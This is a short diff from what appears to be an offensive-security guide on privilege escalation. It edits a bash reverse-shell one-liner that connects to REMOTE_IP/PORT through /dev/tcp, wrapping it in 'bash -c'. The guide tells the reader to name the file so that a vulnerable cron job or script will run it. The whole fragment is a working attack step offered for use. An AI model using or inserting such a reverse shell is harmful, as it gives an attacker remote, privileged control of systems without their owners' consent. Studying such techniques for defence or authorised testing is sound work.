@@ -49,7 +49,8 @@ Copy the bash code block below into a new file and save it.
 #!/bin/bash
 #name.sh
 
-bash -i >& /dev/tcp/REMOTE_IP/PORT 0>&1
+bash -c 'bash -i >& /dev/tcp/REMOTE_IP/PORT 0>&1'
+
 ```
 
 Make sure to match the name of the file to the expected name in the abused privilege escalation cron job or script. 
